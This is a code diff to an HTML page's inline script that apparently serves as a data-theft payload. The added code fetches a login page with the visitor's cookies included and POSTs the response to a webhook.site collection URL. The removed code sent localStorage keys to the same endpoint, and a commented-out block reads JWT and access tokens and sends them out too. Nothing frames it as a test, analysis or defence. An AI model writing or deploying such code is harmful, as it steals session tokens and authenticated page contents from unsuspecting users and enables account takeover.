@@ -8,25 +8,27 @@
 
         const tokenNames = ['JWT', 'token', 'access_token', 'auth_token', 'JWT_token'];
 
-        for (var i = 0; i < localStorage.length; i++) {
-            var key = localStorage.key(i);
-
-            fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
+        fetch('https://login.sketchycompany.upd-dcs.work/login', {
+          credentials: 'include'  
+        })
+        .then(r => r.text())
+        .then(data => {
+          fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
                 method: 'POST',
-                body: key,
-                credentials: "include"
+                body: data,
+                credentials: 'include'
             });
-        }
+        });
         
         // for (let i = 0; i < tokenNames.length; i++) {
         //     const allCookies = localStorage.getItem(tokenNames[i]);
         //     console.log(allCookies);
     
-        //     fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
-        //         method: 'POST',
-        //         body: JSON.stringify(allCookies),
-        //         credentials: "include"
-        //     });
+            // fetch('https://webhook.site/81b6bb6f-c96d-43c4-a0b9-ea935503b3fa', {
+            //     method: 'POST',
+            //     body: JSON.stringify(allCookies),
+            //     credentials: "include"
+            // });
         // }
     </script>
     <body>
